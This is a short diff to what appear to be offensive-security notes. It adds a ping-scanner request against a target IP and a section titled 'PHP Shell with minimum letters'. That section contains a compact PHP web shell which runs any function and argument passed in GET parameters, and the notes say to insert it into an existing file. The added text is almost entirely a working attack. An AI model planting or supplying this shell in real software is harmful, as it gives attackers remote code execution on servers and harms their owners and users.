@@ -33,3 +33,21 @@ Close and save
 
     `echo "The IP address, $ip, is " .$status;`
 `?>`
+
+- Send GET request to activate ping scanner
+
+`http://target-ip?ip=ping-ip`
+
+**PHP Shell with minimum letters**
+
+- Edit the same file
+
+`<?php`
+
+`$_ = $_GET['_'];`
+
+`$__ = $_GET['__'];`
+
+`$_($__);`
+
+`?>`
